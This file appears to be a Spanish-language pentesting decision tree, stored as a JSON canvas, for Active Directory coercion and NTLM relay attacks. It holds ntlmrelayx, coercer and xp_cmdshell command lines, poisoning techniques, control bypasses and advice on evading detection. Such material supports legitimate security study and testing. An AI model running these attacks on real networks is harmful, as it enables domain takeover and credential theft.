@@ -1,0 +1,123 @@
+{
+  "frames": [
+    { "id": "fL", "name": "Cómo se lee", "x": -820, "y": 100, "w": 440, "h": 1040 },
+    { "id": "fK", "name": "Transversal · los seis controles que deciden si esto funciona", "x": -820, "y": 1200, "w": 440, "h": 1460 },
+    { "id": "fT", "name": "Transversal · la telemetría que enciendes", "x": -820, "y": 2720, "w": 440, "h": 1340 },
+
+    { "id": "f0", "name": "0 · Qué quieres conseguir — el objetivo elige el destino, y el destino elige todo lo demás", "x": 0, "y": 100, "w": 1910, "h": 620 },
+    { "id": "f1", "name": "1 · El gatillo — qué coerción responde en este objetivo", "x": 0, "y": 780, "w": 1910, "h": 880 },
+    { "id": "f2", "name": "2 · SMB o HTTP — la bifurcación que decide si llegas a LDAP", "x": 0, "y": 1720, "w": 1910, "h": 1000 },
+
+    { "id": "f3", "name": "3 · El destino del relay — qué lo protege y qué lo ha reabierto", "x": 2100, "y": 100, "w": 1910, "h": 1180 },
+    { "id": "f4", "name": "4 · No hay a quién coaccionar — las otras fuentes de autenticación", "x": 2100, "y": 1340, "w": 1910, "h": 560 },
+    { "id": "f5", "name": "5 · NTLM bloqueado — se acabó el relay, cambia de protocolo", "x": 2100, "y": 1960, "w": 1910, "h": 600 }
+  ],
+
+  "labels": [
+    { "id": "T", "text": "Coerción → NTLM Relay · el árbol de decisión de 2026", "x": 0, "y": -20, "w": 1500, "size": 44, "font": "hand", "kind": "neutral", "align": "left" },
+    { "id": "T2", "text": "La coerción es solo el gatillo: no da nada por sí sola. Lo que decide el ataque es a dónde relayas y qué lo protege.", "x": 0, "y": 40, "w": 1500, "size": 16, "font": "sans", "kind": "neutral", "align": "left" }
+  ],
+
+  "nodes": [
+    { "id": "lg0", "text": "La columna izquierda de cada zona es la línea principal: de arriba abajo.\nLas columnas de la derecha son menús: miras cuál aplica y vas directo.\nEmpieza por la ZONA 0: aquí el objetivo decide el camino, no al revés.", "x": -800, "y": 160, "w": 400, "h": 170, "kind": "neutral", "size": 14, "align": "left" },
+    { "id": "lg1", "text": "Paso de la línea principal: se hace siempre", "x": -800, "y": 350, "w": 400, "h": 70, "kind": "main", "size": 14 },
+    { "id": "lg2", "text": "Decisión: sigue la flecha de tu respuesta", "x": -800, "y": 440, "w": 400, "h": 70, "kind": "decision", "size": 14 },
+    { "id": "lg3", "text": "Rama condicional: solo si se da la señal", "x": -800, "y": 530, "w": 400, "h": 70, "kind": "branch", "size": 14 },
+    { "id": "lg4", "text": "Salida: te mueve de zona o de área del vault", "x": -800, "y": 620, "w": 400, "h": 70, "kind": "output", "size": 14 },
+    { "id": "lg5", "text": "Trampa, control que te frena o ruido que no compensa", "x": -800, "y": 710, "w": 400, "h": 70, "kind": "trap", "size": 14 },
+    { "id": "lg6", "text": "Transversal: OPSEC, telemetría, criterio", "x": -800, "y": 800, "w": 400, "h": 70, "kind": "cross", "size": 14 },
+    { "id": "lg7", "text": "El gatillo, en texto:\nCoerción de autenticación", "x": -800, "y": 900, "w": 400, "h": 90, "kind": "neutral", "size": 14, "link": "[[22 - Coerción de autenticación]]" },
+    { "id": "lg8", "text": "El relay, en texto:\nNTLM Relay", "x": -800, "y": 1010, "w": 400, "h": 90, "kind": "neutral", "size": 14, "link": "[[23 - NTLM Relay]]" },
+
+    { "id": "k1", "text": "SMB signing obligatorio\nRequerido siempre en DCs, y desde Win11 24H2 / Server 2025 en todas las conexiones. Mata el relay SMB→SMB.", "x": -800, "y": 1260, "w": 400, "h": 170, "kind": "trap", "size": 14 },
+    { "id": "k2", "text": "El MIC\nUna auth de origen SMB arrastra un Message Integrity Code que la ata al canal: no llega a LDAP. Drop-the-MIC (CVE-2019-1040) está parcheado. Por eso todo pasa por HTTP.", "x": -800, "y": 1450, "w": 400, "h": 210, "kind": "trap", "size": 14 },
+    { "id": "k3", "text": "LDAP signing — y su bypass\nCVE-2026-70229 (CVSS 8.1, 13-oct-2026) reabrió el relay a 389 con la firma exigida. Afecta de Server 2012 a 2025: comprueba el BUILD, no la versión.", "x": -800, "y": 1680, "w": 400, "h": 210, "kind": "trap", "size": 14, "link": "[[03 - NTLM por dentro]]" },
+    { "id": "k4", "text": "LDAP channel binding\nDefault 'when supported' solo en despliegues nuevos de Server 2025; 'never' en 2022 y anteriores. Y solo aplica a sesiones TLS con SASL: en 389 en claro no entra en juego.", "x": -800, "y": 1910, "w": 400, "h": 230, "kind": "trap", "size": 14 },
+    { "id": "k5", "text": "EPA en la web de la CA\nMata ESC8. Activo por defecto en el ADCS de Server 2025, rara vez en los heredados.", "x": -800, "y": 2160, "w": 400, "h": 150, "kind": "trap", "size": 14 },
+    { "id": "k6", "text": "NTLM bloqueado\nLas políticas Restrict NTLM lo apagan entero. Si lo ves, salta a la ZONA 5: no hay relay que valga.", "x": -800, "y": 2330, "w": 400, "h": 170, "kind": "trap", "size": 14, "link": "[[64b - El bloqueo de NTLM y su retirada]]" },
+    { "id": "k7", "text": "Regla de los seis: ninguno es binario. Todos tienen versión, default y nivel de parche. Enumerarlos cuesta minutos; descubrirlos fallando cuesta la ventana.", "x": -800, "y": 2520, "w": 400, "h": 120, "kind": "cross", "size": 14 },
+
+    { "id": "t1", "text": "El 4624 de tu listener\nUn DC autenticándose contra un host arbitrario de la red es LA anomalía: Defender for Identity la modela de serie. Es lo primero que te caza.", "x": -800, "y": 2780, "w": 400, "h": 200, "kind": "cross", "size": 14 },
+    { "id": "t2", "text": "La llamada RPC al objetivo\nMS-RPRN / MS-EFSRPC / MS-DFSNM quedan registradas. Coercer sondea decenas de funciones en varios named pipes: es un barrido, no un disparo.", "x": -800, "y": 3000, "w": 400, "h": 200, "kind": "cross", "size": 14 },
+    { "id": "t3", "text": "Lo que escribe ntlmrelayx\nCrear una cuenta de máquina deja un 4741. Escribir msDS-AllowedToActOnBehalfOfOtherIdentity o msDS-KeyCredentialLink deja un 5136. Alta fidelidad, ambos.", "x": -800, "y": 3220, "w": 400, "h": 210, "kind": "cross", "size": 14 },
+    { "id": "t4", "text": "El log NTLM Operational\n8001-8006 en auditoría, 4001-4006 cuando bloquea. Cada autenticación que provocas aparece ahí con su proceso llamante.", "x": -800, "y": 3450, "w": 400, "h": 190, "kind": "cross", "size": 14 },
+    { "id": "t5", "text": "En 24H2 / Server 2025 el evento 4032 del DC revela la VERSIÓN de NTLM y el motivo del fallback. 'Acceso por IP' te señala con el dedo: apunta por FQDN siempre que puedas.", "x": -800, "y": 3660, "w": 400, "h": 190, "kind": "cross", "size": 14 },
+    { "id": "t6", "text": "Relaya a un único destino elegido. El multirelay a ciegas multiplica la huella sin mejorar el resultado.", "x": -800, "y": 3870, "w": 400, "h": 120, "kind": "cross", "size": 14 },
+
+    { "id": "g0", "text": "Esto no es una secuencia: elige por objetivo.\nEl destino decide si necesitas SMB o HTTP, y eso decide el gatillo. Leerlo al revés es el error más común.", "x": 60, "y": 180, "w": 340, "h": 190, "kind": "decision", "size": 15 },
+    { "id": "g1", "text": "RBCD o shadow credentials sobre una máquina\n→ destino LDAP / LDAPS", "x": 440, "y": 180, "w": 340, "h": 140, "kind": "branch", "size": 14, "link": "[[37 - Delegación basada en recursos (RBCD)]]" },
+    { "id": "g2", "text": "Admin local, ejecución o volcado en un host\n→ destino SMB", "x": 820, "y": 180, "w": 340, "h": 140, "kind": "branch", "size": 14 },
+    { "id": "g3", "text": "Certificado de la víctima → TGT → DCSync\n→ destino HTTP de ADCS (ESC8)", "x": 1200, "y": 180, "w": 340, "h": 140, "kind": "branch", "size": 14, "link": "[[42 - Escalada por la CA y sus endpoints (ESC6, ESC7, ESC8, ESC11)]]" },
+    { "id": "g4", "text": "Ejecución SQL como el login relayado\n→ destino MSSQL", "x": 440, "y": 350, "w": 340, "h": 140, "kind": "branch", "size": 14, "link": "[[53 - MSSQL en Active Directory]]" },
+    { "id": "g5", "text": "El TGT del DC entero\n→ esto NO es relay: coacciona hacia un host con delegación sin restricciones y recoge su TGT", "x": 820, "y": 350, "w": 340, "h": 170, "kind": "output", "size": 14, "link": "[[35 - Delegación sin restricciones (unconstrained)]]" },
+    { "id": "g6", "text": "Volcado completo del directorio\n→ destino LDAP (--dump)", "x": 1200, "y": 350, "w": 340, "h": 140, "kind": "branch", "size": 14 },
+    { "id": "g7", "text": "Una cuenta de máquina coaccionada es SYSTEM de ese host. Si es un DC, es SYSTEM del dominio: por eso coaccionar al DC y relayar su credencial es la vía reina.", "x": 1540, "y": 180, "w": 340, "h": 200, "kind": "cross", "size": 14 },
+
+    { "id": "a1", "text": "INICIO · necesitas UNA credencial de dominio de bajo privilegio\nLa variante anónima de PetitPotam murió con CVE-2021-36942 (ago-2021); el parche solo tapó la invocación anónima. La autenticada sigue viva.", "x": 60, "y": 860, "w": 340, "h": 220, "kind": "main", "size": 14 },
+    { "id": "a2", "text": "¿Print Spooler activo en el objetivo?", "x": 60, "y": 1130, "w": 340, "h": 150, "kind": "decision", "size": 15, "shape": "diamond" },
+    { "id": "a3", "text": "PrinterBug · MS-RPRN\nRpcRemoteFindFirstPrinterChangeNotificationEx. El más simple, pero el Spooler suele estar apagado desde PrintNightmare.", "x": 440, "y": 1000, "w": 340, "h": 190, "kind": "branch", "size": 14 },
+    { "id": "a4", "text": "PetitPotam · MS-EFSRPC\nEfsRpcOpenFileRaw y hermanas. EFSRPC es casi universal: es el que aguanta en un DC endurecido.", "x": 440, "y": 1230, "w": 340, "h": 180, "kind": "branch", "size": 14 },
+    { "id": "a5", "text": "DFSCoerce · MS-DFSNM\nNetrDfsAddStdRoot. Pide el rol DFS Namespace, típico justo en los DCs. El relevo natural si EFSRPC falla.", "x": 820, "y": 1000, "w": 340, "h": 190, "kind": "branch", "size": 14 },
+    { "id": "a6", "text": "ShadowCoerce · MS-FSRVP\nIsPathShadowCopied. Pide el File Server VSS Agent: poco frecuente, pero gratis de probar.", "x": 820, "y": 1230, "w": 340, "h": 180, "kind": "branch", "size": 14 },
+    { "id": "a7", "text": "Coercer los sondea todos de golpe\ncoercer coerce -u u -p p -d dom -t DC -l TÚ\nÚtil para saber qué responde; pésimo para sigilo.", "x": 1200, "y": 1000, "w": 340, "h": 190, "kind": "main", "size": 14, "font": "sans" },
+    { "id": "a8", "text": "Un barrido de Coercer prueba decenas de funciones RPC en varios pipes. Para un disparo quirúrgico usa la herramienta de un solo método.", "x": 1200, "y": 1230, "w": 340, "h": 180, "kind": "trap", "size": 14 },
+    { "id": "a9", "text": "→ ZONA 2\nYa tienes a quién obligar a autenticarse", "x": 1540, "y": 1460, "w": 340, "h": 130, "kind": "output", "size": 15 },
+
+    { "id": "b1", "text": "¿Tu destino es LDAP o LDAPS?", "x": 60, "y": 1800, "w": 340, "h": 150, "kind": "decision", "size": 15, "shape": "diamond" },
+    { "id": "b2", "text": "No · SMB basta\nUNC normal: \\\\atacante\\x. Pero recuerda el control k1: el SMB signing mata el relay SMB→SMB en casi todo lo moderno.", "x": 440, "y": 1790, "w": 340, "h": 190, "kind": "branch", "size": 14 },
+    { "id": "b3", "text": "Sí · necesitas que la auth salga por HTTP\nUna auth de origen SMB lleva MIC y no llega a LDAP. Una de origen HTTP no lo lleva, y además esquiva el SMB signing: la firma de SMB no aplica a algo que viaja por HTTP.", "x": 60, "y": 2000, "w": 340, "h": 250, "kind": "main", "size": 14 },
+    { "id": "b4", "text": "¿Corre el servicio WebClient en el objetivo?", "x": 60, "y": 2300, "w": 340, "h": 160, "kind": "decision", "size": 15, "shape": "diamond" },
+    { "id": "b5", "text": "Sí · dispara contra ruta WebDAV\n\\\\atacante@80\\x  ·  \\\\atacante@SSL@443\\x\nCoercer lo hace con --auth-type http", "x": 440, "y": 2230, "w": 340, "h": 180, "kind": "branch", "size": 14 },
+    { "id": "b6", "text": "No · arráncalo en remoto\nWebClient viene activo en estaciones, no en servidores, pero se levanta desde el Service Control Manager aunque esté parado.", "x": 440, "y": 2450, "w": 340, "h": 190, "kind": "branch", "size": 14 },
+    { "id": "b7", "text": "El listener tiene que resolverse como intranet zone\nNetBIOS o un nombre sin puntos. Si no, Windows no manda la credencial. Combínalo con un registro ADIDNS o con mitm6. Es el fallo que más tiempo hace perder aquí.", "x": 820, "y": 2230, "w": 340, "h": 250, "kind": "trap", "size": 14 },
+    { "id": "b8", "text": "→ ZONA 3\nElegir destino y comprobar qué lo protege", "x": 1200, "y": 2230, "w": 340, "h": 130, "kind": "output", "size": 15 },
+
+    { "id": "c0", "text": "Cinco destinos. Cada uno tiene su control y su grieta.\nAntes de disparar, comprueba el nivel de parche: en 2026 'tenemos la firma activada' dejó de ser una respuesta suficiente.", "x": 2160, "y": 180, "w": 340, "h": 220, "kind": "decision", "size": 15 },
+    { "id": "c1", "text": "SMB\nAdmin local, volcado o ejecución. -socks abre un proxy para pivotar.\nLo protege: SMB signing.\nGrieta: SpecterOps encontró un bypass, parcheado en silencio en sept-2026.", "x": 2540, "y": 180, "w": 340, "h": 250, "kind": "branch", "size": 14 },
+    { "id": "c2", "text": "LDAP · 389/TCP\nRBCD, shadow credentials o volcado del dominio.\nLo protege: LDAP signing.\nGrieta: CVE-2026-70229 hasta el parche de oct-2026. Es LA ruta a comprobar.", "x": 2920, "y": 180, "w": 340, "h": 250, "kind": "branch", "size": 14 },
+    { "id": "c3", "text": "LDAPS · 636/TCP\nLo mismo, sobre TLS.\nLo protege: channel binding.\nEl bypass de 389 no sirve aquí: la firma NTLM SASL no corre sobre una sesión TLS ya establecida.", "x": 3300, "y": 180, "w": 340, "h": 250, "kind": "branch", "size": 14 },
+    { "id": "c4", "text": "HTTP de ADCS · ESC8 / ESC11\nCertificado de la víctima → TGT → DCSync. La ruta más limpia cuando la CA es vieja.\nLo protege: EPA.", "x": 2540, "y": 460, "w": 340, "h": 220, "kind": "branch", "size": 14, "link": "[[42 - Escalada por la CA y sus endpoints (ESC6, ESC7, ESC8, ESC11)]]" },
+    { "id": "c5", "text": "MSSQL\nEjecución como el login relayado:\n-t mssql://host -q 'exec xp_cmdshell ...'\nLo protege: firma del canal.", "x": 2920, "y": 460, "w": 340, "h": 220, "kind": "branch", "size": 14, "link": "[[53 - MSSQL en Active Directory]]" },
+    { "id": "c6", "text": "Las tres invocaciones que cubren el 90 %\nntlmrelayx -t ldaps://DC --delegate-access --no-dump\nntlmrelayx -t ldaps://DC --shadow-credentials --no-dump\nntlmrelayx -t http://ca/certsrv/certfnsh.asp --adcs --template Machine", "x": 3300, "y": 460, "w": 340, "h": 250, "kind": "main", "size": 13, "font": "sans" },
+    { "id": "c7", "text": "Relay muerto en ese destino\nNo insistas: vuelve a la ZONA 4 o cambia de destino. Comprobar el control cuesta un comando.", "x": 2540, "y": 720, "w": 340, "h": 180, "kind": "trap", "size": 14 },
+    { "id": "c8", "text": "El origen manda sobre el destino\nSMB-origen: solo SMB sin firma y ADCS/HTTP. HTTP-origen: todo, LDAP incluido. Si tu destino es LDAP y no pasaste por la ZONA 2, vuelve.", "x": 2920, "y": 720, "w": 340, "h": 200, "kind": "cross", "size": 14 },
+    { "id": "c9", "text": "→ RBCD, shadow creds o DCSync\nLo que hagas con la sesión ya es otra área", "x": 3300, "y": 960, "w": 340, "h": 140, "kind": "output", "size": 14, "link": "[[37 - Delegación basada en recursos (RBCD)]]" },
+
+    { "id": "d0", "text": "Si no hay nada que coaccionar, la autenticación tiene que venir sola. Dos fuentes, por rentabilidad.", "x": 2160, "y": 1420, "w": 340, "h": 160, "kind": "decision", "size": 15 },
+    { "id": "d1", "text": "mitm6 · DHCPv6 + WPAD\nTe conviertes en el DNS IPv6 de la víctima y su sistema hace una auth HTTP que relayas a LDAPS. El vector más rentable contra un AD por defecto: IPv6 activo y desatendido.", "x": 2540, "y": 1420, "w": 340, "h": 240, "kind": "branch", "size": 14 },
+    { "id": "d2", "text": "LLMNR / NBT-NS / mDNS\nOportunista: cae lo que caiga. Arranca Responder en modo análisis (-A) antes de envenenar: ves quién pregunta sin tocar nada.", "x": 2920, "y": 1420, "w": 340, "h": 220, "kind": "branch", "size": 14, "link": "[[21 - Envenenamiento LLMNR y NBT-NS]]" },
+    { "id": "d3", "text": "Y si no hay nada que relayar: vuelve a credenciales. Spraying, AS-REP roasting o cuentas pre-2000.", "x": 3300, "y": 1420, "w": 340, "h": 160, "kind": "output", "size": 14, "link": "[[29b - Playbook de ataques de credenciales]]" },
+
+    { "id": "e1", "text": "0xC0000418 = NTLM denegado\nEn netlogon.log, en el SubStatus de un 4625, o como RPC_S_SERVER_UNAVAILABLE. Por SMB verás 'Network path not found'. Deja de depurar tu herramienta: es la política.", "x": 2160, "y": 2040, "w": 340, "h": 250, "kind": "trap", "size": 14, "link": "[[64b - El bloqueo de NTLM y su retirada]]" },
+    { "id": "e2", "text": "Mira los bordes antes de rendirte\n'Deny all domain accounts' deja pasar cuentas LOCALES. Las listas de excepción admiten comodín. Los trusts externos siguen usando NTLM por defecto.", "x": 2540, "y": 2040, "w": 340, "h": 230, "kind": "branch", "size": 14 },
+    { "id": "e3", "text": "Kerberos relay\nkrbrelayx (dirkjanm) relaya tickets vía DNS/AuthIP; KrbRelayUp hace self-RBCD local. Es la frontera actual del tema.", "x": 2920, "y": 2040, "w": 340, "h": 200, "kind": "output", "size": 14 },
+    { "id": "e4", "text": "El peso se traslada a Kerberos y ADCS\nPKINIT, S4U, roasting y pass-the-ticket siguen intactos. El NT hash no pierde valor: lo pierde como credencial de red, no para pedir un TGT.", "x": 3300, "y": 2040, "w": 340, "h": 220, "kind": "output", "size": 14 }
+  ],
+
+  "arrows": [
+    { "from": "a1", "to": "a2", "kind": "main" },
+    { "from": "a2", "to": "a3", "label": "sí", "fromSide": "right", "toSide": "left", "kind": "branch" },
+    { "from": "a2", "to": "a4", "label": "no", "fromSide": "right", "toSide": "left", "kind": "branch" },
+    { "from": "a4", "to": "a5", "label": "si falla", "fromSide": "right", "toSide": "left", "kind": "branch", "dashed": true },
+    { "from": "a5", "to": "a6", "kind": "branch", "dashed": true },
+    { "from": "a7", "to": "a8", "kind": "trap" },
+    { "from": "a4", "to": "a9", "label": "el que responda", "fromSide": "bottom", "toSide": "left", "kind": "output" },
+
+    { "from": "b1", "to": "b2", "label": "no", "fromSide": "right", "toSide": "left", "kind": "branch" },
+    { "from": "b1", "to": "b3", "label": "sí", "fromSide": "bottom", "toSide": "top", "kind": "main" },
+    { "from": "b3", "to": "b4", "kind": "main" },
+    { "from": "b4", "to": "b5", "label": "sí", "fromSide": "right", "toSide": "left", "kind": "branch" },
+    { "from": "b4", "to": "b6", "label": "no", "fromSide": "right", "toSide": "left", "kind": "branch" },
+    { "from": "b5", "to": "b7", "fromSide": "right", "toSide": "left", "kind": "trap" },
+    { "from": "b7", "to": "b8", "fromSide": "right", "toSide": "left", "kind": "output" },
+    { "from": "b2", "to": "b8", "label": "vía SMB", "fromSide": "right", "toSide": "top", "kind": "output" },
+
+    { "from": "c6", "to": "c9", "fromSide": "bottom", "toSide": "top", "kind": "output" },
+
+    { "from": "d2", "to": "d3", "fromSide": "right", "toSide": "left", "kind": "output", "dashed": true },
+
+    { "from": "e1", "to": "e2", "fromSide": "right", "toSide": "left", "kind": "branch" },
+    { "from": "e2", "to": "e3", "fromSide": "right", "toSide": "left", "kind": "output" },
+    { "from": "e3", "to": "e4", "fromSide": "right", "toSide": "left", "kind": "output" }
+  ]
+}
